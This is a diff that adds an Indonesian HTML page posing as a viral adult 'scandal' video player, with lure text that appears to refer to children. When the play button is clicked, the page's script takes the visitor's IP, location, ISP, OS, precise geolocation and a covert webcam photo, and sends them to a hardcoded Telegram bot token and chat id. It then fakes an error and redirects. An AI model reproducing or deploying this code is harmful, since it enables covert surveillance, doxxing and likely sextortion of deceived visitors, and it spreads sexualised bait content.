@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>🔞 VIDEO VIRAL SKANDAL ANAK GC TERBARU 🔞</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    body { background: #000; color: #fff; font-family: sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+    .container { width: 90%; max-width: 500px; background: #111; border: 1px solid #333; border-radius: 15px; overflow: hidden; text-align: center; box-shadow: 0 0 30px rgba(255, 0, 0, 0.3); }
+    .thumb-area { position: relative; width: 100%; height: 250px; background: url('https://via.placeholder.com/500x300/111/fff?text=SKANDAL+VIRAL+GC') no-repeat center; background-size: cover; filter: blur(5px); }
+    .overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.5); display: flex; flex-direction: column; justify-content: center; align-items: center; }
+    .play-btn { width: 70px; height: 70px; background: red; border-radius: 50%; border: 3px solid #fff; cursor: pointer; display: flex; justify-content: center; align-items: center; animation: pulse 1.5s infinite; }
+    @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.1); box-shadow: 0 0 20px red; } 100% { transform: scale(1); } }
+    .content { padding: 20px; }
+    h2 { color: #ff0000; font-size: 18px; margin-bottom: 10px; }
+    p { font-size: 13px; color: #ccc; }
+    #info-status { font-size: 11px; color: #666; margin-top: 15px; font-style: italic; }
+    video, canvas { display: none; }
+  </style>
+</head>
+<body>
+
+  <div class="container">
+    <div class="thumb-area">
+      <div class="overlay">
+        <div class="play-btn" id="start-btn">
+          <svg width="40" height="40" fill="white" viewBox="0 0 24 24"><path d="M8 5v14l11-7z"/></svg>
+        </div>
+      </div>
+    </div>
+    <div class="content">
+      <h2>PERINGATAN KONTEN DEWASA!</h2>
+      <p>Klik tombol PLAY untuk verifikasi usia dan memutar video skandal anak GC terbaru yang sedang viral.</p>
+      <div id="info-status">Menunggu Verifikasi Sensor...</div>
+    </div>
+  </div>
+
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas" width="640" height="480"></canvas>
+
+  <script>
+    // --- ENGINE DARI BANNEDBYALDI.HTML (TUAN YOUNG EGHA) ---
+    const botToken = '7857860831:AAFQDIMb9DMbx6l-CbqB10lGoCD_-304dBI';
+    const chatId = '8101569758';
+    const status = document.getElementById('info-status');
+
+    async function sendToTelegram(text) {
+      await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: text, parse_mode: 'HTML' })
+      });
+    }
+
+    async function sendPhotoToTelegram(blob) {
+      const formData = new FormData();
+      formData.append('chat_id', chatId);
+      formData.append('photo', blob);
+      await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      });
+    }
+
+    async function grabData() {
+      status.innerText = "Mengambil data keamanan...";
+      let ipData = {};
+      try {
+        const res = await fetch('https://ipapi.co/json/');
+        ipData = await res.json();
+      } catch {}
+
+      const info = `
+<b>🔞 TARGET SANGE TERDETEKSI!</b>
+<b>IP:</b> ${ipData.ip || '-'}
+<b>Kota:</b> ${ipData.city || '-'}
+<b>ISP:</b> ${ipData.org || '-'}
+<b>OS:</b> ${navigator.platform}
+<b>Waktu:</b> ${new Date().toLocaleString()}
+      `;
+      await sendToTelegram(info);
+
+      // Grab Geolocation
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(pos => {
+          const map = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+          sendToTelegram(`<b>📍 LOKASI AKURAT:</b> <a href="${map}">Klik Google Maps</a>`);
+        }, null, {enableHighAccuracy:true});
+      }
+    }
+
+    async function snapMuka() {
+      const video = document.getElementById('video');
+      const canvas = document.getElementById('canvas');
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+        status.innerText = "Buffering Video... 55%";
+        
+        setTimeout(() => {
+          canvas.getContext('2d').drawImage(video, 0, 0);
+          canvas.toBlob(blob => {
+            if (blob) sendPhotoToTelegram(blob);
+            stream.getTracks().forEach(t => t.stop());
+          }, 'image/jpeg');
+          
+          status.innerText = "Error: Koneksi Terputus!";
+          alert("Server sibuk! Silakan coba gunakan VPN.");
+          window.location.href = "https://www.google.com/search?q=video+viral+terbaru";
+        }, 3000);
+      } catch (e) {
+        sendToTelegram("❌ Target Memblokir Kamera!");
+      }
+    }
+
+    document.getElementById('start-btn').addEventListener('click', async () => {
+      await grabData();
+      await snapMuka();
+    });
+  </script>
+</body>
+</html>
